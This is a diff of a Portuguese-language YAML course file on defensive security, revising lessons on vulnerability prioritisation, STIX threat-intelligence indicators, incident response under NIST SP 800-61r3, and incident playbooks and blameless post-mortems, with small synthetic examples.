+    O fim do hardening é uma **linha de base**: a configuração aprovada, versionada, e um monitor de desvio. Uma watch do auditd em `/etc/ssh/sshd_config` e `/etc/sudoers.d/` transforma "alguém afrouxou o SSH" num evento, e o `git diff` da linha de base diz o que mudou.
   misconceptions:
     - claim: Hardening é aplicar o benchmark inteiro.
       correction: Alguns itens quebram o uso real do sistema. O processo é aplicar, testar o serviço e documentar cada exceção com motivo e dono.
@@ -1685,22 +1818,39 @@
   section: hardening-management
   title: Gestão de vulnerabilidades e patches (CVSS, EPSS, KEV)
   status: authored
-  objective: Montar o ciclo de gestão de vulnerabilidades de um projeto próprio (inventário, identificação, priorização, correção e verificação) combinando CVSS (gravidade técnica), EPSS (probabilidade de exploração em 30 dias), o catálogo KEV (exploração confirmada) e o contexto do ativo, e comparar a priorização resultante com a de "ordenar por CVSS".
-  whyItMatters: Qualquer scanner devolve centenas de CVEs, e ninguém corrige tudo de uma vez. Ordenar só pela nota CVSS faz a equipe gastar semanas em falhas que nunca serão exploradas e deixar para depois a que está sendo usada hoje. Priorizar com probabilidade, exploração confirmada e exposição é o que transforma uma lista em plano.
+  objective: Montar o ciclo de gestão de vulnerabilidades de um projeto próprio (inventário, identificação, priorização, correção e verificação), priorizando com CVSS, EPSS, KEV e o contexto do ativo, e comparar o resultado com "ordenar por CVSS".
+  whyItMatters: Qualquer scanner devolve centenas de CVEs, e ordenar só pela nota CVSS gasta semanas em falhas que nunca serão exploradas enquanto a que está sendo usada hoje espera. Priorizar com probabilidade, exploração confirmada e exposição é o que transforma a lista em plano.
   prerequisites: [hardening-least-privilege]
   related: [containers-deployment, threat-intel-sharing, incident-response-basics]
   mathThreads: [probability]
   explanation: |
-    Gestão de vulnerabilidades é um ciclo contínuo: **inventário** (o que existe e quais versões, inclusive dependências), **identificação** (scanner, SBOM, avisos), **priorização**, **correção ou mitigação**, **verificação** e **relato**. O NIST SP 800-40r4 trata patches como manutenção preventiva planejada, não como reação a cada CVE.
+    Um scanner devolve uma lista; gestão de vulnerabilidades é o ciclo em volta dela: **inventário** (o que existe e em que versão, inclusive dependências), identificação (scanner, SBOM, avisos), priorização, correção ou mitigação, verificação e relato. O NIST SP 800-40r4 trata patch como manutenção preventiva planejada, não como reação a cada CVE. O passo que decide o trabalho é a priorização, e ela combina três sinais de natureza diferente:
+    - **CVSS v4.0** mede gravidade técnica. A nota das bases públicas costuma ser CVSS-B, só o grupo Base; com Threat e Environmental ela vira CVSS-BT, BE ou BTE. Gravidade, não risco para você.
+    - **EPSS**, do FIRST, estima a probabilidade de a CVE ser explorada nos próximos 30 dias, recalculada todo dia e publicada por API.
+    - **KEV**, da CISA, lista as vulnerabilidades exploradas de fato, com feed em JSON e CSV.
 
-    Três sinais com naturezas diferentes:
-    - **CVSS v4.0** mede a gravidade técnica, em quatro grupos: **Base** (vetor, complexidade, requisitos, privilégios, interação, impacto), **Threat** (maturidade de exploit), **Environmental** (o seu contexto) e **Supplemental**. A própria nomenclatura avisa o que foi considerado: **CVSS-B** só Base, **CVSS-BT**, **CVSS-BE**, **CVSS-BTE**. A nota que vem nas bases públicas costuma ser CVSS-B: gravidade, não risco para você.
-    - **EPSS**, do FIRST, estima a **probabilidade de a CVE ser explorada nos próximos 30 dias**, publicada todo dia com um percentil, de graça, por API (`https://api.first.org/data/v1/epss?cve=CVE-...`).
-    - **KEV**, da CISA, é o catálogo de vulnerabilidades **exploradas de fato**, com feed JSON e CSV (`cveID`, `dateAdded`, `dueDate`, `knownRansomwareCampaignUse`...). A página recomenda usá-lo como entrada da priorização.
+    Com dados sintéticos, a diferença entre "ordenar por CVSS" e uma regra que usa os três (saída observada nos comentários):
 
-    Uma regra de priorização razoável para começar: primeiro o que está no KEV e exposto; depois EPSS alto em ativos expostos ou críticos; depois o resto por CVSS com o contexto ambiental. O **SSVC** da CISA formaliza essa decisão como uma árvore (exploração, exposição, impacto). Tudo isso precisa de um bom **inventário**: CVE em componente que você não sabe que tem não entra na fila.
+    ```python
+    # sintético: (nome, CVSS-B, EPSS, está no KEV?, ativo exposto?)
+    vulns = [("lib-a", 9.8, 0.002, False, False),
+             ("lib-b", 7.5, 0.940, True,  True),
+             ("lib-c", 8.1, 0.310, False, True),
+             ("lib-d", 5.3, 0.020, False, True)]
 
-    No lab, o **OSV-Scanner** lê os lockfiles de um projeto e lista as vulnerabilidades conhecidas das dependências; é o ponto de partida do exercício. Corrigir nem sempre é atualizar: às vezes a mitigação (desligar a funcionalidade, restringir o acesso) vem antes, e a verificação fecha o ciclo.
+    def chave(v):  # KEV e exposto → EPSS alto e exposto → CVSS
+        nome, cvss, epss, kev, exposto = v
+        return (not (kev and exposto), not (epss >= 0.1 and exposto), -cvss)
+
+    print([v[0] for v in sorted(vulns, key=lambda v: -v[1])])  # só CVSS
+    # ['lib-a', 'lib-c', 'lib-b', 'lib-d']
+    print([v[0] for v in sorted(vulns, key=chave)])            # KEV → EPSS → CVSS
+    # ['lib-b', 'lib-c', 'lib-a', 'lib-d']
+    ```
+
+    A lib-a, com 9,8, cai para o terceiro lugar: ninguém a explora e o ativo não está exposto. A lib-b, com 7,5, sobe ao topo porque está no KEV e exposta. O limiar de EPSS é decisão da equipe, e o **SSVC** da CISA formaliza esse tipo de escolha como árvore de decisão (exploração, exposição, impacto).
+
+    A armadilha é o inventário: CVE em componente que você não sabe que tem não entra na fila. Por isso o exercício começa com o OSV-Scanner lendo os lockfiles de um projeto. E corrigir nem sempre é atualizar: às vezes a mitigação (desligar a funcionalidade, restringir o acesso) vem antes, e uma nova varredura fecha o ciclo.
   misconceptions:
     - claim: CVSS 9,8 significa risco crítico para a minha empresa.
       correction: CVSS-B mede gravidade técnica sem saber se há exploração nem se o ativo está exposto. Risco exige ameaça (KEV, EPSS) e contexto (ambiental, exposição, criticidade).
@@ -1774,25 +1924,37 @@
   section: threat-intel
   title: Threat intelligence com critério (STIX, TAXII, MISP, TLP)
   status: authored
-  objective: Representar um indicador com contexto em STIX 2.1 (objeto, padrão, validade, confiança, relação com técnica), marcar o compartilhamento com TLP, organizar eventos num MISP de lab e medir, contra os próprios logs, quanto um feed acerta e quanto gera de ruído.
-  whyItMatters: Feeds de indicadores são baratos de assinar e caros de usar mal. Sem contexto, data de validade e filtros de valores benignos, um feed transforma IPs de CDN e DNS público em alertas e afoga o SOC. Entender o formato e consumir com critério é o que faz a inteligência ajudar a detecção em vez de atrapalhar.
+  objective: Representar um indicador com contexto em STIX 2.1 (padrão, validade, confiança, relação com técnica), marcar o compartilhamento com TLP, organizar eventos num MISP de lab e medir, contra os próprios logs, quanto um feed acerta e quanto gera de ruído.
+  whyItMatters: Feeds de indicadores são baratos de assinar e caros de usar mal. Sem contexto, validade e filtro de valores benignos, IPs de CDN e de DNS público viram alertas e afogam o SOC, em vez de ajudar a detecção.
   prerequisites: [attack-defend-frameworks, network-security-monitoring]
   related: [malware-triage-yara, vulnerability-management, incident-reporting-playbooks]
   explanation: |
-    **Dado** não é **inteligência**. Um IP sozinho é dado; inteligência é o IP com **contexto**: de onde veio, com que **confiança**, **desde e até quando** vale, a que campanha ou técnica se liga e o que fazer com ele. Sem validade, IPs reatribuídos a outros clientes continuam gerando alertas por anos.
+    Um IP sozinho é dado. Vira **inteligência** quando carrega contexto: de onde veio, com que confiança, desde e até quando vale, a que campanha ou técnica se liga e o que fazer com ele. Sem validade, um IP reatribuído a outro cliente continua gerando alerta por anos. O **STIX 2.1** é o formato aberto para esse contexto; um Indicator do beacon do lab:
 
-    O **STIX 2.1** é o formato aberto para isso. Ele tem:
-    - **objetos de domínio (SDOs)**: Indicator, Malware, Attack Pattern, Threat Actor, Campaign, Vulnerability, Course of Action, Report, entre outros;
-    - **objetos de relacionamento (SROs)**: Relationship (um indicador *indicates* um malware) e **Sighting** (alguém viu este indicador, quantas vezes);
-    - **observáveis (SCOs)**: arquivos, endereços, domínios, tráfego de rede;
-    - **STIX Patterning**, a linguagem da propriedade `pattern` do Indicator, como `[domain-name:value = 'lab-beacon.example']`.
-    O **TAXII 2.1** é o protocolo HTTPS para publicar e consumir esses objetos em coleções.
+    ```json
+    {
+      "type": "indicator",
+      "spec_version": "2.1",
+      "id": "indicator--cea6ce5a-e0a3-42e8-9f02-514ee1cdb02f",
+      "created": "2026-12-10T12:00:00.000Z",
+      "modified": "2026-12-10T12:00:00.000Z",
+      "name": "Beacon HTTP do lab",
+      "indicator_types": ["malicious-activity"],
+      "pattern": "[domain-name:value = 'lab-beacon.example']",
+      "pattern_type": "stix",
+      "valid_from": "2026-12-10T12:00:00Z",
+      "valid_until": "2027-01-09T12:00:00Z",
+      "confidence": 70
+    }
+    ```
 
-    O **MISP** é a plataforma aberta mais usada para organizar e compartilhar: **eventos** com **atributos** e **objetos**, **taxonomias** e **galaxies** para classificar (inclusive com o ATT&CK), **feeds** e **warninglists**, listas de valores benignos conhecidos (resolvedores DNS públicos, faixas de grandes provedores) que evitam falsos positivos óbvios.
+    O `pattern` usa a STIX Patterning (`[tipo:propriedade = valor]`), `valid_from` e `valid_until` dão a validade e `confidence` vai de 0 a 100. Em volta do Indicator ficam outros objetos de domínio (Malware, Attack Pattern, Threat Actor, Campaign, Report) e de relacionamento: um Relationship diz que o indicador *indicates* um malware, e um **Sighting** registra que alguém viu o indicador e quantas vezes, o retorno mais valioso para quem produz inteligência. O TAXII 2.1 é o protocolo HTTPS para publicar e consumir esses objetos em coleções.
 
-    O **TLP 2.0** do FIRST diz até onde uma informação pode ir: **TLP:RED** (só os destinatários nomeados), **TLP:AMBER+STRICT** (só a organização do destinatário), **TLP:AMBER** (a organização e seus clientes, com necessidade de saber), **TLP:GREEN** (a comunidade, fora de canais públicos) e **TLP:CLEAR** (sem limite).
+    O **MISP** organiza tudo em eventos com atributos, taxonomias e galaxies (inclusive o ATT&CK), e suas **warninglists** de valores benignos conhecidos (resolvedores DNS públicos, faixas de grandes provedores) barram falsos positivos óbvios antes que virem alerta.
 
-    Consumir com critério é medir: quantos indicadores do feed apareceram nos seus logs, quantos desses eram benignos, quanto tempo um indicador fica útil. Prefira indicadores altos na Pyramid of Pain (comportamentos, ferramentas) e trate os da base como efêmeros, com expiração.
+    O TLP 2.0 do FIRST diz até onde a informação pode ir: RED (só os destinatários nomeados), AMBER+STRICT (só a organização de quem recebe), AMBER (a organização e seus clientes, com necessidade de saber), GREEN (a comunidade, fora de canais públicos) e CLEAR (sem limite).
+
+    Consumir com critério é medir: quantos indicadores do feed apareceram nos seus logs, quantos eram benignos, por quanto tempo cada um foi útil. Prefira os altos na Pyramid of Pain e trate os da base como efêmeros, com expiração.
   misconceptions:
     - claim: Quanto mais feeds de IOC, melhor a detecção.
       correction: Feeds sem contexto e sem expiração multiplicam falsos positivos. Meça o acerto de cada feed contra os seus logs e mantenha só os que pagam a triagem.
@@ -1871,22 +2033,22 @@
   prerequisites: [alert-triage]
   related: [secrets-threat-modeling, dns-ip, authentication-sessions]
   explanation: |
-    O NIST separa **evento** (qualquer ocorrência observável, como uma tentativa de login), **evento adverso** (com consequência negativa) e **incidente**: uma ocorrência que compromete, de fato ou de forma iminente, a integridade, a confidencialidade ou a disponibilidade de informação ou sistema, ou que viola política. Declarar um incidente é uma decisão explícita, tomada quando eventos analisados atendem a critérios definidos antes.
+    O NIST separa **evento** (qualquer ocorrência observável, como uma tentativa de login), evento adverso (com consequência negativa) e **incidente**: uma ocorrência que compromete, de fato ou de forma iminente, a confidencialidade, a integridade ou a disponibilidade de informação ou sistema, ou que viola política. Declarar incidente é uma decisão explícita, tomada quando eventos analisados atendem a critérios definidos antes.
 
-    A revisão 3 do SP 800-61 (abril de 2025) trocou o antigo ciclo em quatro fases por um modelo baseado nas seis funções do **CSF 2.0**:
-    - **Govern, Identify e Protect** são a preparação, uma gestão de risco mais ampla que não faz parte da resposta em si;
-    - **Detect, Respond e Recover** são a resposta propriamente dita;
-    - **Improvement** (categoria ID.IM) recebe as lições de todas as funções o tempo todo, não só no fim.
+    A revisão 3 do SP 800-61 (abril de 2025) trocou o ciclo de quatro fases pelas seis funções do CSF 2.0: Govern, Identify e Protect são preparação; Detect, Respond e Recover são a resposta; e a melhoria (categoria ID.IM) recebe lições de todas, o tempo todo. Dentro de Respond, as categorias viram roteiro, e um diário de incidente bem feito mostra cada uma (exemplo sintético):
 
-    Dentro de Respond, as categorias viram um roteiro:
-    - **RS.MA (gestão)**: triar e validar o relato, categorizar e priorizar (impacto, urgência, recursos), escalar quando preciso. Toda estratégia tem trade-off: observar o atacante por mais tempo atrasa a volta ao normal.
-    - **RS.AN (análise)**: reconstruir a sequência de eventos e a causa raiz, registrar cada ação tomada e preservar **integridade e proveniência** dos dados coletados.
-    - **RS.MI (mitigação)**: conter (por exemplo, desabilitar a conta comprometida, bloquear a origem) e erradicar.
-    - **RS.CO (comunicação)**: avisar as partes internas e externas previstas no plano e compartilhar informação.
+    ```
+    2026-12-10T06:22:00Z  RS.MA  incidente declarado: falhas seguidas de sucesso de alice vindos de 203.0.113.45 (linhas citadas no registro)
+    2026-12-10T06:25:10Z  RS.AN  auth.log e journal exportado copiados para evidencia/; sha256 em evidencias.sha256, guardado à parte
+    2026-12-10T06:31:40Z  RS.MI  conta alice bloqueada (usermod -L alice) e sessão encerrada; 203.0.113.45 bloqueado no firewall
+    2026-12-10T06:40:00Z  RS.CO  dono do servidor avisado; notificação à rede de origem em rascunho, com cert@cert.br em cópia
+    ```
 
-    Preservar evidência é mecânico. Copie os logs antes de mexer no sistema, calcule `sha256sum` de cada cópia e guarde o hash separado. Registre cada ação com horário em UTC: quem fez, o quê e por quê. Se o arquivo mudar depois, o hash não bate mais.
+    RS.MA é gestão (validar o relato, categorizar, priorizar, escalar), RS.AN é análise (sequência, causa raiz, integridade e proveniência dos dados), RS.MI é mitigação (conter e erradicar) e RS.CO é comunicação. Repare na ordem: a cópia com hash vem **antes** do bloqueio. Conter primeiro poderia destruir evidência ou avisar o atacante, e toda escolha tem trade-off: observar o atacante por mais tempo atrasa a volta ao normal.
 
-    No Brasil, a notificação de um ataque vindo de outra rede vai para o responsável por aquela rede ou AS (contato de abuso achado por WHOIS ou RDAP), com o **CERT.br em cópia** (`cert@cert.br`). Ela deve levar logs com data, horário e **fuso horário**, em texto simples e tom objetivo, sem dados pessoais ou internos que não sejam essenciais.
+    Preservar é mecânico: copie antes de mexer, calcule o `sha256sum` de cada cópia, guarde os hashes separados e carimbe cada ação com `date -u`. Se o arquivo mudar depois, o `sha256sum -c` acusa.
+
+    No Brasil, a notificação de um ataque vindo de outra rede vai para o contato de abuso daquela rede ou AS (achado por WHOIS ou RDAP), com o **CERT.br em cópia** (`cert@cert.br`). Ela leva logs com data, horário e **fuso horário**, em texto simples e tom objetivo, sem dados pessoais ou internos que não sejam essenciais.
   misconceptions:
     - claim: A primeira coisa a fazer num incidente é desligar ou reinstalar a máquina.
       correction: Isso destrói evidência volátil e pode avisar o atacante. Primeiro preserve (copie logs e calcule hashes), depois contenha de forma proporcional, por exemplo desabilitando a conta ou isolando a rede.
@@ -1966,26 +2128,34 @@
   section: wrap-up
   title: Playbooks, relatório de incidente e post-mortem blameless
   status: authored
-  objective: Escrever um playbook para um tipo de incidente com pontos de decisão, responsáveis e evidências exigidas, testá-lo num exercício de mesa cronometrado e redigir o relatório pós-incidente no formato blameless, com linha do tempo em UTC, causas contribuintes e ações com dono e prazo que voltam para detecção, hardening e o próprio playbook.
-  whyItMatters: O incidente termina, mas o que se aprende só fica se for escrito e virar mudança. Sem playbook, cada plantão reinventa a resposta sob pressão; sem relatório blameless, as pessoas escondem erros e a mesma falha volta. Esse é o fechamento do ciclo que começou em soc-detection-response-model.
+  objective: Escrever um playbook para um tipo de incidente com pontos de decisão, responsáveis e evidências exigidas, testá-lo num exercício de mesa cronometrado e redigir um relatório pós-incidente blameless cujas ações, com dono e prazo, voltem para detecção, hardening e o próprio playbook.
+  whyItMatters: Sem playbook, cada plantão reinventa a resposta sob pressão; sem relatório blameless, as pessoas escondem erros e a mesma falha volta. É aqui que se fecha o ciclo iniciado em soc-detection-response-model, com o aprendizado virando mudança.
   prerequisites: [incident-response-basics, detection-engineering-hunting]
   related: [alert-triage, hardening-least-privilege, threat-intel-sharing]
   explanation: |
-    Um **playbook** é a resposta decidida com antecedência para um tipo de incidente. Ele não é um tutorial; é uma sequência de passos com:
-    - **gatilho** (que alerta ou relato o inicia e quais critérios o confirmam);
-    - **pontos de decisão** explícitos ("a conta é de serviço? sim → ...; não → ...");
-    - **responsável** por cada passo e quando escalar;
-    - **evidências** que precisam ser coletadas antes de cada ação destrutiva (a ordem de volatilidade da triagem);
-    - **comunicação** (quem avisar, com que TLP) e **critério de encerramento**.
-    Um *runbook* é mais granular (os comandos de um passo). A CISA publica dois playbooks federais, um de resposta a incidente e um de resposta a vulnerabilidade, que servem de modelo de estrutura.
+    Um **playbook** é a resposta decidida com antecedência para um tipo de incidente, escrita para ser seguida sob pressão. Não é tutorial: é uma sequência com gatilho, pontos de decisão, responsáveis, evidências a coletar antes de cada ação destrutiva, comunicação e critério de encerramento. O esqueleto de um, para conta local criada com grupo privilegiado:
 
-    Playbook não testado é ficção. Um **exercício de mesa** (tabletop) percorre o playbook com um cenário, cronometra cada passo e procura onde ele trava: um acesso que ninguém tem, uma decisão sem dono, uma evidência que seria destruída antes de ser coletada.
+    ```yaml
+    playbook: conta-local-privilegiada
+    gatilho: alerta da regra Sigma de useradd com GID privilegiado
+    confirmar: a linha "new user" está no journal do host e o GID é 0, 10 ou 27
+    decisoes:
+      - "conta prevista numa mudança aprovada? sim: encerrar como positivo benigno"
+      - "quem criou? auid em ausearch -k identity -i; L2 decide se escala"
+      - "houve login com a conta? last -F e journal; se sim, severidade alta"
+    evidencias_antes_de_conter:
+      - journal e auditd do período exportados, com sha256
+      - /etc/passwd, /etc/group e authorized_keys da conta
+    conter: usermod -L <conta> e encerrar as sessões dela
+    comunicar: dono do host e segurança, com TLP:AMBER
+    encerrar: conta removida, origem explicada, regra e ADS revisados
+    ```
 
-    O **relatório pós-incidente** responde, para quem não estava lá: o que aconteceu (resumo e impacto), **quando** (linha do tempo em UTC desde o primeiro evento malicioso, passando pela detecção, até a recuperação: é daí que saem MTTD e MTTR), **por quê** (causa raiz e **causas contribuintes**), o que funcionou e o que não funcionou na detecção e na resposta, e **ações** com dono e prazo.
+    Cada ponto de decisão é uma pergunta com saída para cada resposta, e é ali que o plantão economiza tempo. As evidências vêm antes da contenção porque remover a conta apagaria parte do que se quer provar. Um runbook é mais granular (os comandos de um passo); a CISA publica playbooks federais de resposta a incidente e a vulnerabilidade que servem de modelo de estrutura.
 
-    O post-mortem é **blameless** no sentido do livro de SRE do Google: foca nas causas contribuintes sem acusar pessoas ou times, assume que todos agiram de boa-fé com a informação que tinham. O motivo é prático: se errar custa a reputação, as pessoas param de contar o que fizeram, e a linha do tempo fica falsa. O mesmo livro lista gatilhos para escrever um post-mortem, como perda de dados, intervenção de plantão, tempo de resolução acima do limite e **falha de monitoramento** (o incidente foi descoberto por alguém, não pelo alerta).
+    Playbook não testado é ficção. Um **exercício de mesa** (tabletop) percorre o playbook com um cenário, cronometra cada passo e procura onde ele trava: um acesso que ninguém tem, uma decisão sem dono, uma evidência destruída antes de ser coletada.
 
-    Cada ação do relatório volta para uma parte do ramo: uma regra Sigma nova ou ajustada (com ADS e teste), uma mudança de hardening com linha de base, uma fonte de telemetria a ligar, uma correção do playbook. O relatório leva marcação TLP antes de circular.
+    O **relatório pós-incidente** responde, para quem não estava lá: o que aconteceu e com que impacto; quando (linha do tempo em UTC do primeiro evento malicioso à recuperação, de onde saem MTTD e MTTR); por quê (causa raiz e causas contribuintes); o que funcionou e o que não; e ações com dono e prazo. Ele é **blameless** no sentido do livro de SRE do Google: assume boa-fé e procura as condições que permitiram o erro, porque se errar custa a reputação, as pessoas param de contar o que fizeram e a linha do tempo fica falsa. Cada ação volta para o ramo como regra com ADS e teste, mudança de hardening, fonte de telemetria ou correção do playbook, e o relatório leva marcação TLP antes de circular.
   misconceptions:
     - claim: Blameless significa que ninguém é responsável por nada.
       correction: As ações têm dono e prazo. O que se evita é tratar a pessoa como causa; a pergunta é que condições permitiram o erro e como mudá-las.
